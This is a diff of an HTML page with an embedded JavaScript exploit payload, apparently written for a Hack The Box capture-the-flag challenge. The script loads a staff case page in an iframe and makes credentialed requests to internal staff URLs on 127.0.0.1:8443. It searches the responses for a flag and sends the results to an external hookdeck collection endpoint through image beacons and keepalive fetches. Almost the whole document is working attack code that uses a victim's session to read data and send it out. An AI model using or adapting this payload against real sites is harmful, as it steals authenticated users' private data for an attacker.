@@ -1,15 +1,16 @@
 <!doctype html><meta charset="utf-8"><title>source docket</title><body>under review</body>
 <script>
 const C="https://inspect.hookdeck.com/e/yd3cznnizrub1e";
-const TARGET="https://127.0.0.1:8443/staff/cases/BT-017/graph.mjs";
+const G="https://127.0.0.1:8443/staff/cases/BT-017/graph.mjs";
+const D="https://127.0.0.1:8443/staff";
 const CASE="https://127.0.0.1:8443/staff/cases/BT-017";
 const R={t:"result"};
 const beam=o=>{const q="?r="+encodeURIComponent(JSON.stringify(o)).slice(0,3500);try{new Image().src=C+q;}catch{}try{fetch(C+q,{mode:"no-cors",keepalive:true}).catch(()=>{});}catch{}};
-try{const f=document.createElement("iframe");f.src=CASE;f.onload=()=>R.frame="ok";f.onerror=()=>R.frame="err";document.body.appendChild(f);}catch(e){R.frame="x:"+e.message;}
+try{const f=document.createElement("iframe");f.src=CASE;f.onload=()=>R.frame="ok";f.onerror=()=>R.frame="err";document.body.appendChild(f);}catch(e){R.frame="x";}
 (async()=>{
-  try{const r=await fetch(TARGET,{credentials:"include",mode:"no-cors",redirect:"manual"});R.auth=r.type;}catch(e){R.auth="err:"+e.message;}
-  try{const r=await fetch(TARGET,{credentials:"include"});const b=await r.text();R.status=r.status;const m=b.match(/HTB\{[^}]*\}/);R.flag=m?m[0]:null;if(!m)R.body=b.slice(0,120);}catch(e){R.read="err:"+e.message;}
-  try{const m=await import(TARGET);R.import=m.caseGraph?.transfers?.find(t=>t.id==="T-8814")?.reference||"loaded";}catch(e){R.import="err:"+e.message;}
+  try{const r=await fetch(D,{credentials:"include",redirect:"manual"});R.dash=r.type;}catch(e){R.dash="err:"+e.message;}
+  try{const r=await fetch(G,{credentials:"include",redirect:"manual"});R.gman=r.type;}catch(e){R.gman="err:"+e.message;}
+  try{const r=await fetch(G,{credentials:"include"});const b=await r.text();R.status=r.status;const m=b.match(/HTB\{[^}]*\}/);R.flag=m?m[0]:null;if(!m)R.body=b.slice(0,100);}catch(e){R.read="err:"+e.message;}
   beam(R);
 })();
 setTimeout(()=>beam(R),9000);
